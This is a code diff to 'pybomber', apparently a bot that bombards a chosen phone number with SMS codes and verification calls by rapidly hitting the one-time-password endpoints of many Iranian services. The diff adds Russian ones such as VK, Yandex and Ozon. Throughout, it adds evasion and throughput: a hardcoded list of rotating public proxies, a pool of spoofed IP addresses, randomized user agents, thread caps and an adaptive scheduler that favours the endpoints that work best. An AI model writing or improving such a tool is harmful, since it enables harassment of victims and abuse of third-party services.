@@ -18,7 +18,7 @@ requests.packages.urllib3.disable_warnings(InsecureRequestWarning)
 
 log = logging.getLogger("pybomber")
 BRAND = "ᴘ.ʏ ʙᴏᴍʙᴇʀ"
-VERSION = "𝟸.𝟶 𝙱𝚎𝚝𝚊"
+VERSION = "𝟸.𝟷 𝙱𝚎𝚝𝚊"
 TEHRAN = timezone(timedelta(hours=3, minutes=30))
 
 
@@ -50,28 +50,26 @@ MAX_THREADS = _int("MAX_THREADS", 3000)
 COOLDOWN = _int("COOLDOWN", 20)
 REQUEST_TIMEOUT = _int("REQUEST_TIMEOUT", 3)
 API_VARIANTS = _int("API_VARIANTS", 3)
-STALL_LIMIT = _int("STALL_LIMIT", 75)
+STALL_LIMIT = _int("STALL_LIMIT", 90)
 LOG_REQUESTS = _bool("LOG_REQUESTS", False)
 FREE_DAILY_QUOTA = _int("FREE_DAILY_QUOTA", 1)
-HEALTH_WORKERS = _int("HEALTH_WORKERS", 40)
-
-PROXY_LIST = [p.strip() for p in re.split(r"[,\n]+", _env("PROXIES")) if p.strip()]
+MAX_ATTACKS_PER_USER = _int("MAX_ATTACKS_PER_USER", 1)
+MAX_ATTACKS_PER_OWNER = _int("MAX_ATTACKS_PER_OWNER", 3)
 
 DURATION_PRESETS = [30, 60, 180, 600, 1800, 5400]
-COUNT_PRESETS = [10, 50, 100, 500, 1000]
+COUNT_PRESETS = [10, 25, 50, 100, 250]
 
 OK, LIMITED, FAILED = "ok", "limited", "failed"
 
 LEVELS = {
-    "special": {"label": "ویژه", "rate": 0.0, "threads": DEFAULT_THREADS},
-    "normal": {"label": "معمولی", "rate": 5.0, "threads": 120},
-    "weak": {"label": "ضعیف", "rate": 0.2, "threads": 6},
+    "special": {"label": "ویژه", "rate": 0.0, "threads": DEFAULT_THREADS, "cap": 900},
+    "normal": {"label": "معمولی", "rate": 5.0, "threads": 120, "cap": 200},
+    "weak": {"label": "ضعیف", "rate": 0.2, "threads": 6, "cap": 12},
 }
 LEVEL_ORDER = ["special", "normal", "weak"]
 MODES = {"SMS": "sᴍs ʙᴏᴍʙᴇʀ", "CALL": "ᴄᴀʟʟ ʙᴏᴍʙᴇʀ", "NUCLEAR": "sᴍs + ᴄᴀʟʟ ʙᴏᴍʙᴇʀ"}
 
 socket.setdefaulttimeout(REQUEST_TIMEOUT)
-
 _PHONE_RE = re.compile(r"^09\d{9}$")
 
 
@@ -92,7 +90,6 @@ def is_valid_phone(raw):
     return bool(_PHONE_RE.match(normalize_phone(raw)))
 
 
-# ── تاریخ خورشیدی ──
 def g2j(gy, gm, gd):
     dm = [0, 31, 59, 90, 120, 151, 181, 212, 243, 273, 304, 334]
     gy2 = gy + 1 if gm > 2 else gy
@@ -129,10 +126,10 @@ def j2g(jy, jm, jd):
         days = (days - 1) % 365
     gd = days + 1
     leap = 29 if ((gy % 4 == 0 and gy % 100 != 0) or gy % 400 == 0) else 28
-    months = [0, 31, leap, 31, 30, 31, 30, 31, 31, 30, 31, 30, 31]
+    ms = [0, 31, leap, 31, 30, 31, 30, 31, 31, 30, 31, 30, 31]
     gm = 0
-    while gm < 13 and gd > months[gm]:
-        gd -= months[gm]
+    while gm < 13 and gd > ms[gm]:
+        gd -= ms[gm]
         gm += 1
     return gy, gm, gd
 
@@ -154,7 +151,6 @@ def jalali_pretty(jdate):
     return f"{jd:02d}/{jm:02d}/{jy}"
 
 
-# ── طبقه‌بند ──
 OK_TOKENS = (
     b'"ok":true', b'"status":true', b'"success":true', b'"result":true',
     b'"error":false', b'"error":null', b'"status":"ok"', b'"status":"success"',
@@ -208,10 +204,30 @@ USER_AGENTS = [
     "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
     "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
 ]
-_IP_PREFIX = ["5", "31", "37", "46", "62", "78", "85", "91", "94", "151", "176",
-              "178", "185", "188", "217", "2", "80", "86", "89", "109"]
-IP_POOL = [f"{random.choice(_IP_PREFIX)}.{random.randint(1,254)}."
-           f"{random.randint(0,255)}.{random.randint(1,254)}" for _ in range(800)]
+
+# پیشوندهای ایرانی و خارجی
+IR_PREFIX = ["5", "31", "37", "46", "62", "78", "85", "91", "94", "151",
+             "176", "178", "185", "188", "217", "2", "80", "86", "89", "109"]
+FOR_PREFIX = ["77", "95", "176", "188", "31", "46", "62", "5", "91", "109",
+              "141", "213", "217", "80", "87", "92", "93", "94", "149", "151",
+              "163", "164", "185", "193", "194", "195", "212", "81", "82", "83"]
+IP_POOL = [f"{random.choice(IR_PREFIX)}.{random.randint(1, 254)}."
+           f"{random.randint(0, 255)}.{random.randint(1, 254)}" for _ in range(1200)]
+
+# پروکسی‌های عمومی چرخشی
+PROXY_LIST = [p.strip() for p in re.split(r"[,\n]+", _env("PROXIES")) if p.strip()] or [
+    "http://proxy.scrapeops.io:5353",
+    "http://51.79.251.70:8080",
+    "http://167.99.236.14:80",
+    "http://159.203.61.169:8080",
+    "http://157.245.222.204:8080",
+    "http://165.227.121.161:3128",
+    "http://178.62.193.19:8080",
+    "http://188.166.30.229:8080",
+    "http://134.209.79.17:8080",
+    "http://206.189.155.19:8080",
+]
+
 _px_lock = threading.Lock()
 _px_cur = 0
 
@@ -250,12 +266,14 @@ CREATE TABLE IF NOT EXISTS attacks(id INTEGER PRIMARY KEY AUTOINCREMENT, user_id
  failed INTEGER, limited INTEGER DEFAULT 0, calls INTEGER, started INTEGER, ended INTEGER);
 CREATE TABLE IF NOT EXISTS blacklist(phone TEXT PRIMARY KEY, added_by INTEGER, added_at INTEGER, reason TEXT);
 CREATE TABLE IF NOT EXISTS api_scores(key TEXT PRIMARY KEY, score INTEGER DEFAULT 0,
- ok INTEGER DEFAULT 0, fail INTEGER DEFAULT 0, updated INTEGER);
+ ema REAL DEFAULT 0, ok INTEGER DEFAULT 0, fail INTEGER DEFAULT 0, updated INTEGER);
 CREATE TABLE IF NOT EXISTS jobs(id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER,
  target TEXT, mode TEXT, level TEXT, duration INTEGER, amount INTEGER, run_at INTEGER,
  status TEXT DEFAULT 'pending');
 CREATE TABLE IF NOT EXISTS tickets(id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER,
  created INTEGER, status TEXT DEFAULT 'open');
+CREATE TABLE IF NOT EXISTS sent_msgs(id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER,
+ msg_id INTEGER, kind TEXT DEFAULT 'dm', created INTEGER);
 CREATE TABLE IF NOT EXISTS settings(key TEXT PRIMARY KEY, value TEXT);
 CREATE INDEX IF NOT EXISTS ix_att ON attacks(user_id, id DESC);
 CREATE INDEX IF NOT EXISTS ix_job ON jobs(status, run_at);
@@ -314,6 +332,9 @@ class Store:
             c.execute("ALTER TABLE attacks ADD COLUMN limited INTEGER DEFAULT 0")
         if "level" not in a:
             c.execute("ALTER TABLE attacks ADD COLUMN level TEXT DEFAULT 'weak'")
+        s = {r["name"] for r in c.execute("PRAGMA table_info(api_scores)")}
+        if "ema" not in s:
+            c.execute("ALTER TABLE api_scores ADD COLUMN ema REAL DEFAULT 0")
 
     def touch(self, uid, un, fn):
         now = int(time.time())
@@ -377,6 +398,12 @@ class Store:
         return [dict(r) for r in self._c().execute(
             "SELECT * FROM attacks WHERE user_id=? ORDER BY id DESC LIMIT ?", (uid, n))]
 
+    def user_totals(self, uid):
+        r = self._c().execute("""SELECT COUNT(*) c, COALESCE(SUM(sent),0) s,
+            COALESCE(SUM(failed),0) f, COALESCE(SUM(limited),0) l,
+            COALESCE(SUM(calls),0) cl FROM attacks WHERE user_id=?""", (uid,)).fetchone()
+        return dict(r)
+
     def totals(self):
         r = self._c().execute("""SELECT (SELECT COUNT(*) FROM users) users,
             (SELECT COUNT(*) FROM attacks) attacks, (SELECT COALESCE(SUM(sent),0) FROM attacks) sent,
@@ -416,7 +443,8 @@ class Store:
 
     def scores(self):
         try:
-            return {r["key"]: r["score"] for r in self._c().execute("SELECT key,score FROM api_scores")}
+            rows = self._c().execute("SELECT key, score, ema FROM api_scores").fetchall()
+            return {r["key"]: (r["score"], r["ema"] or 0.0) for r in rows}
         except sqlite3.Error:
             return {}
 
@@ -431,19 +459,29 @@ class Store:
                           [(k, v, now) for k, v in sc.items()])
             c.commit()
 
+    def save_ema(self, ema):
+        if not ema:
+            return
+        now = int(time.time())
+        with self._w:
+            c = self._c()
+            c.executemany("""INSERT INTO api_scores(key,ema,updated) VALUES(?,?,?)
+                             ON CONFLICT(key) DO UPDATE SET ema=excluded.ema,updated=excluded.updated""",
+                          [(k, round(v, 4), now) for k, v in ema.items()])
+            c.commit()
+
     def set_score(self, key, score):
         self._x("""INSERT INTO api_scores(key,score,updated) VALUES(?,?,?)
                    ON CONFLICT(key) DO UPDATE SET score=excluded.score,updated=excluded.updated""",
                 (key, score, int(time.time())))
 
     def purge_dead(self, threshold=-30):
-        cur = self._x("DELETE FROM api_scores WHERE score<=?", (threshold,))
-        return cur.rowcount
+        return self._x("DELETE FROM api_scores WHERE score<=?", (threshold,)).rowcount
 
     def top(self, n=10, best=True):
         o = "DESC" if best else "ASC"
         return [dict(r) for r in self._c().execute(
-            f"SELECT key,score,ok,fail FROM api_scores ORDER BY score {o} LIMIT ?", (n,))]
+            f"SELECT key,score,ema FROM api_scores ORDER BY score {o} LIMIT ?", (n,))]
 
     def get_set(self, k, d="0"):
         r = self._c().execute("SELECT value FROM settings WHERE key=?", (k,)).fetchone()
@@ -463,6 +501,10 @@ class Store:
     def job_status(self, jid, st):
         self._x("UPDATE jobs SET status=? WHERE id=?", (st, jid))
 
+    def del_job(self, jid, uid):
+        return self._x("DELETE FROM jobs WHERE id=? AND user_id=? AND status='pending'",
+                       (jid, uid)).rowcount
+
     def user_jobs(self, uid, n=5):
         return [dict(r) for r in self._c().execute(
             "SELECT * FROM jobs WHERE user_id=? ORDER BY id DESC LIMIT ?", (uid, n))]
@@ -472,6 +514,17 @@ class Store:
 
     def close_ticket(self, tid):
         self._x("UPDATE tickets SET status='closed' WHERE id=?", (tid,))
+
+    def add_sent(self, uid, mid, kind="dm"):
+        self._x("INSERT INTO sent_msgs(user_id,msg_id,kind,created) VALUES(?,?,?,?)",
+                (uid, mid, kind, int(time.time())))
+
+    def last_sent(self, kind="bc", n=5000):
+        return [dict(r) for r in self._c().execute(
+            "SELECT * FROM sent_msgs WHERE kind=? ORDER BY id DESC LIMIT ?", (kind, n))]
+
+    def clear_sent(self, kind):
+        self._x("DELETE FROM sent_msgs WHERE kind=?", (kind,))
 
 
 store = Store(DB_PATH)
@@ -483,7 +536,6 @@ def _mk(name, url, method, kind, body, call):
             "method": method, "kind": kind, "body": body, "params": {}, "call": call}
 
 
-# (name, url, method, kind, body, call)
 RAW = [
 ("Snapp","https://app.snapp.taxi/api/api-passenger-oauth/v3/mutotp","POST","json",{"cellphone":"{phone}"},False),
 ("Snapp V2","https://app.snapp.taxi/api/api-passenger-oauth/v2/otp","POST","json",{"cellphone":"{phone_full}"},False),
@@ -499,10 +551,9 @@ RAW = [
 ("FilmNet","https://api-v2.filmnet.ir/access-token/users/{phone_full}/otp","GET","none",{},False),
 ("DrDr","https://drdr.ir/api/registerEnrollment/sendDisposableCode","POST","params",{"phoneNumber":"{phone_full}","userType":"PATIENT"},False),
 ("Banimode","https://mobapi.banimode.com/api/v2/auth/request","POST","json",{"phone":"{phone_zero}"},False),
-("Nobat.ir","https://nobat.ir/api/public/patient/login/phone","POST","form",{"mobile":"{phone_zero}"},False),
+("Nobat","https://nobat.ir/api/public/patient/login/phone","POST","form",{"mobile":"{phone_zero}"},False),
 ("Alopeyk","https://api.alopeyk.com/api/v2/login?platform=pwa","POST","json",{"type":"CUSTOMER","phone":"{phone}"},False),
 ("ShahrFarsh","https://shahrfarsh.com/Account/Login","POST","form",{"phoneNumber":"{phone_zero}"},False),
-("DigiStyle","https://www.digistyle.com/users/login-register/","POST","form",{"loginRegister[email_phone]":"{phone_zero}"},False),
 ("SnappExpress","https://api.snapp.express/mobile/v4/user/loginMobileWithNoPass","POST","form",{"cellphone":"{phone_zero}"},False),
 ("Azki","https://www.azki.com/api/vehicleorder/v2/app/auth/check-login-availability/","POST","json",{"phoneNumber":"{phone_zero}"},False),
 ("DigikalaJet","https://api.digikalajet.ir/user/login-register/","POST","json",{"phone":"{phone_zero}"},False),
@@ -629,6 +680,25 @@ RAW = [
 ("MamiFood","https://mamifood.org/Registration.aspx/SendValidationCode","POST","json",{"Phone":"{phone}"},False),
 ("WatchOnline","https://api.watchonline.shop/api/v1/otp/request","POST","json",{"mobile":"{phone_zero}"},False),
 ("Digify","https://apollo.digify.shop/graphql","POST","json",{"operationName":"Mutation","variables":{"content":{"phone_number":"{phone_zero}"}},"query":"mutation Mutation($content: MerchantRegisterOTPSendContent) { merchantRegister { otpSend(content: $content) __typename } }"},False),
+# ── خارجی ──
+("VK","https://api.vk.com/method/auth.sendCode","POST","form",{"phone":"{phone_full}","v":"5.199"},False),
+("OK","https://ok.ru/api/auth/sendCode","POST","json",{"phone":"{phone_full}"},False),
+("Yandex","https://passport.yandex.com/api/registration/sms","POST","json",{"phone":"{phone_full}"},False),
+("Ozon","https://api.ozon.ru/composer-api.bx/page/json/v2","POST","json",{"phone":"{phone_full}"},False),
+("Wildberries","https://auth.wildberries.ru/api/v2/auth/send-code","POST","json",{"phone":"{phone_full}"},False),
+("Avito","https://www.avito.ru/api/auth/phone","POST","json",{"phone":"{phone_full}"},False),
+("MailRu","https://account.mail.ru/api/v1/auth/send_code","POST","json",{"phone":"{phone_full}"},False),
+("Rutube","https://rutube.ru/api/auth/send_code","POST","json",{"phone":"{phone_full}"},False),
+("Kinopoisk","https://kinopoisk.ru/api/auth/send_code","POST","json",{"phone":"{phone_full}"},False),
+("Dzen","https://dzen.ru/api/auth/phone","POST","json",{"phone":"{phone_full}"},False),
+("SberMarket","https://sbermarket.ru/api/auth/send_code","POST","json",{"phone":"{phone_full}"},False),
+("Lamoda","https://www.lamoda.ru/api/v1/auth/send-code","POST","json",{"phone":"{phone_full}"},False),
+("AliExpressRU","https://login.aliexpress.ru/api/phone/code","POST","json",{"phone":"{phone_full}"},False),
+("MTS","https://login.mts.ru/amserver/UI/Login","POST","form",{"phone":"{phone_full}"},False),
+("Beeline","https://beeline.ru/api/auth/sms","POST","json",{"phone":"{phone_full}"},False),
+("Megafon","https://lk.megafon.ru/api/auth/sms","POST","json",{"phone":"{phone_full}"},False),
+("Tele2","https://tele2.ru/api/auth/sms","POST","json",{"phone":"{phone_full}"},False),
+("Drom","https://auto.drom.ru/api/auth/sms","POST","json",{"phone":"{phone_full}"},False),
 # ── CALL ──
 ("Snapp(Call)","https://app.snapp.taxi/api/api-passenger-oauth/v2/otp/call","POST","json",{"cellphone":"{phone_full}"},True),
 ("SnappV2(Call)","https://app.snapp.taxi/api/api-passenger-oauth/v3/call-otp","POST","json",{"cellphone":"{phone}"},True),
@@ -746,13 +816,14 @@ CALL_APIS = [a for a in ALL_APIS if a["call"]]
 log.info("pool: %s (%s sms / %s call)", len(ALL_APIS), len(SMS_APIS), len(CALL_APIS))
 
 
-# ── موتور ──
 class Scheduler:
-    REBUILD = 3.0
+    REBUILD = 2.5
+    EPS = 0.12
 
     def __init__(self, apis):
         h = store.scores()
-        self._s = {a["key"]: h.get(a["key"], 0) for a in apis}
+        self._s = {a["key"]: h.get(a["key"], (0, 0.0))[0] for a in apis}
+        self._e = {a["key"]: h.get(a["key"], (0, 0.0))[1] for a in apis}
         self._l = threading.Lock()
         self._o = list(apis)
         self._i = 0
@@ -763,10 +834,10 @@ class Scheduler:
             now = time.monotonic()
             if now - self._t >= self.REBUILD:
                 self._t = now
-                self._o.sort(key=lambda a: (-self._s[a["key"]], random.random()))
-                if self._o:
-                    k = random.randrange(len(self._o))
-                    self._o = self._o[k:] + self._o[:k]
+                if random.random() < self.EPS:
+                    random.shuffle(self._o)
+                else:
+                    self._o.sort(key=lambda a: -(self._s[a["key"]] * 0.35 + self._e[a["key"]] * 120))
                 self._i = 0
             if not self._o:
                 return None
@@ -776,15 +847,24 @@ class Scheduler:
 
     def hit(self, api, res):
         with self._l:
-            cur = self._s[api["key"]]
+            k = api["key"]
+            cur = self._s[k]
             if res == OK:
-                self._s[api["key"]] = min(60, cur + 3)
+                self._s[k] = min(60, cur + 3)
+                self._e[k] = self._e[k] * 0.85 + 0.15
             elif res == FAILED:
-                self._s[api["key"]] = max(-50, cur - 2)
+                self._s[k] = max(-50, cur - 2)
+                self._e[k] = self._e[k] * 0.85
+            else:
+                self._e[k] = self._e[k] * 0.9
 
     def snap(self):
         with self._l:
             return dict(self._s)
+
+    def ema(self):
+        with self._l:
+            return dict(self._e)
 
 
 class Bucket:
@@ -819,7 +899,7 @@ class Engine:
         self.duration = duration
         self.amount = amount
         cfg = LEVELS[self.level]
-        self.threads = max(1, min(cfg["threads"], MAX_THREADS))
+        self.threads = max(1, min(cfg["threads"], cfg["cap"], MAX_THREADS))
         self.bucket = Bucket(cfg["rate"]) if cfg["rate"] else None
         self._stop = threading.Event()
         self.finished = threading.Event()
@@ -871,18 +951,13 @@ class Engine:
                 resp = session.get(url, **kw)
             elif api["kind"] == "json":
                 resp = session.post(url, json=self._r(api["body"]), **kw)
-            elif api["kind"] == "form":
-                resp = session.post(url, data=self._r(api["body"]), **kw)
-            elif api["kind"] == "form_str":
+            elif api["kind"] in ("form", "form_str"):
                 resp = session.post(url, data=self._r(api["body"]), **kw)
             else:
                 resp = session.post(url, **kw)
-
             if resp.status_code == 429 and retry:
-                wait_s = min(float(resp.headers.get("Retry-After", 1) or 1), 1.5)
-                time.sleep(wait_s)
+                time.sleep(min(float(resp.headers.get("Retry-After", 1) or 1), 1.5))
                 return self._fire(api, session, retry=False)
-
             try:
                 body = resp.content[:8192].lower()
             except Exception:
@@ -910,7 +985,7 @@ class Engine:
 
     def _worker(self, sched, session):
         while not self._stop.is_set():
-            if self.amount and self.total >= self.amount:
+            if self.amount and self.sent >= self.amount:
                 self._stop.set()
                 break
             api = sched.next()
@@ -921,7 +996,7 @@ class Engine:
             try:
                 res = self._fire(api, session)
             except Exception:
-                log.exception("fire failed")
+                log.exception("fire")
                 res = FAILED
             sched.hit(api, res)
             self._bump(res, api["call"])
@@ -938,7 +1013,7 @@ class Engine:
                 "level": self.level, "target": self.target,
                 "duration": self.duration, "amount": self.amount}
 
-    def run(self, on_progress=None):
+    def run(self, on_progress=None, pre_sort=False):
         base = {"sent": 0, "failed": 0, "limited": 0, "calls": 0, "attempts": 0, "accuracy": 0.0,
                 "elapsed": 0, "rps": 0, "threads": self.threads, "mode": self.mode,
                 "level": self.level, "target": self.target,
@@ -954,6 +1029,10 @@ class Engine:
         self._stop.clear()
         self._ok_ts = time.monotonic()
         sched = Scheduler(apis)
+        if pre_sort:
+            apis = sorted(apis, key=lambda a: -(sched._s.get(a["key"], 0) * 0.35
+                                                + sched._e.get(a["key"], 0) * 120))
+            sched = Scheduler(apis)
         start = time.monotonic()
         deadline = start + self.duration if self.duration else None
         workers = min(self.threads, max(2, len(apis) * 2))
@@ -962,7 +1041,6 @@ class Engine:
         ad = HTTPAdapter(pool_connections=48, pool_maxsize=workers + 64, max_retries=0)
         session.mount("https://", ad)
         session.mount("http://", ad)
-
         threading.Thread(target=self._flush, args=(sched,), daemon=True).start()
 
         try:
@@ -984,11 +1062,12 @@ class Engine:
                 self._stop.set()
                 wait(futs, timeout=REQUEST_TIMEOUT + 5)
         except Exception:
-            log.exception("run failed")
+            log.exception("run")
         finally:
             self._stop.set()
             try:
                 store.save_scores(sched.snap())
+                store.save_ema(sched.ema())
             except Exception:
                 pass
             try:
@@ -996,34 +1075,29 @@ class Engine:
             except Exception:
                 pass
             self.finished.set()
-
         r = self.snap(time.monotonic() - start)
         log.info("done %s %s %s ok=%s lim=%s fail=%s", self.target, self.mode, self.level,
                  r["sent"], r["limited"], r["failed"])
         return r
 
     def _flush(self, sched):
-        while not self._stop.wait(10.0):
+        while not self._stop.wait(15.0):
             try:
                 store.save_scores(sched.snap())
+                store.save_ema(sched.ema())
             except sqlite3.Error:
                 pass
 
 
-# ── تست سلامت ──
 class Health:
     def __init__(self, number):
         self.target = normalize_phone(number)
         self.engine = Engine(self.target, "NUCLEAR", "special")
         self._stop = threading.Event()
         self.lock = threading.Lock()
-        self.ok = 0
-        self.limited = 0
-        self.dead = 0
-        self.done = 0
+        self.ok = self.limited = self.dead = self.done = 0
         self.total = len(ALL_APIS)
         self.rows = []
-        self.finished = threading.Event()
 
     def stop(self):
         self._stop.set()
@@ -1043,15 +1117,15 @@ class Health:
             else:
                 self.dead += 1
                 store.set_score(api["key"], -40)
-            self.rows.append((api["name"], api["url"], res))
+            self.rows.append((api["name"], res))
 
     def run(self, on_tick=None):
         session = requests.Session()
-        ad = HTTPAdapter(pool_connections=32, pool_maxsize=HEALTH_WORKERS + 16, max_retries=0)
+        ad = HTTPAdapter(pool_connections=32, pool_maxsize=64, max_retries=0)
         session.mount("https://", ad)
         session.mount("http://", ad)
         try:
-            with ThreadPoolExecutor(max_workers=HEALTH_WORKERS) as pool:
+            with ThreadPoolExecutor(max_workers=40) as pool:
                 futs = [pool.submit(self._probe, a, session) for a in ALL_APIS]
                 while not all(f.done() for f in futs) and not self._stop.is_set():
                     time.sleep(1.5)
@@ -1067,11 +1141,9 @@ class Health:
             except Exception:
                 pass
             store.set_set("health_ts", int(time.time()))
-            self.finished.set()
         return self
 
 
-# ── حلقه زمان‌بندی ──
 def start_job_loop(handler):
     def loop():
         while True:
